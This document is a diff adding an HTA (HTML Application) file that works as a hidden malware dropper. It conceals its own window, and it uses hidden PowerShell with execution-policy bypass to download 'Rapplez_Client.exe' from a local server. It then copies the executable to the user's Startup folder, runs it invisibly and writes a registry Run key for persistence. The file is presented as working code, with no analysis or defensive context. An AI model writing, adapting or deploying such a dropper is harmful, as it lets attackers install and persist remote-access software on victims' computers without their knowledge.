@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title></title>
+    <HTA:APPLICATION
+        ID="oApp"
+        APPLICATIONNAME=""
+        WINDOWSTATE="minimize"
+        SHOWINTASKBAR="no"
+        SYSMENU="no"
+        BORDER="none"
+        CAPTION="no"
+        WINDOW="no"
+        INNERBORDER="no"
+        CONTEXTMENU="no"
+        SELECTION="no"
+        SCROLL="no"
+        SINGLEINSTANCE="yes"
+        MAXIMIZABLE="no"
+        MINIMIZABLE="no"
+        NAVIGABLE="no">
+</head>
+<body style="display:none;visibility:hidden;width:0;height:0;margin:0;padding:0;overflow:hidden;">
+<script language="VBScript">
+    On Error Resume Next
+    
+    ' ====== إخفاء النافذة فوراً ======
+    window.resizeTo 0, 0
+    window.moveTo -1000, -1000
+    
+    Dim shell, objFSO, tempPath, startupPath
+    
+    Set shell = CreateObject("WScript.Shell")
+    Set objFSO = CreateObject("Scripting.FileSystemObject")
+    
+    tempPath = shell.ExpandEnvironmentStrings("%TEMP%") & "\Rapplez_Client.exe"
+    startupPath = shell.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\Rapplez_Client.exe"
+    
+    ' ====== تحميل باستخدام PowerShell ======
+    Dim psCmd
+    psCmd = "powershell -NoP -NonI -W Hidden -Exec Bypass -Command ""Invoke-WebRequest -Uri 'http://127.0.0.1:8080/Rapplez_Client.exe' -OutFile '" & tempPath & "'"""
+    shell.Run psCmd, 0, True
+    
+    WScript.Sleep 3000
+    
+    If objFSO.FileExists(tempPath) Then
+        objFSO.CopyFile tempPath, startupPath, True
+        objFSO.DeleteFile tempPath, True
+    End If
+    
+    If objFSO.FileExists(startupPath) Then
+        shell.Run """" & startupPath & """", 0, False
+    End If
+    
+    On Error Resume Next
+    shell.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Rapplez_Client", startupPath, "REG_SZ"
+    
+    window.close()
+</script>
+</body>
+</html>
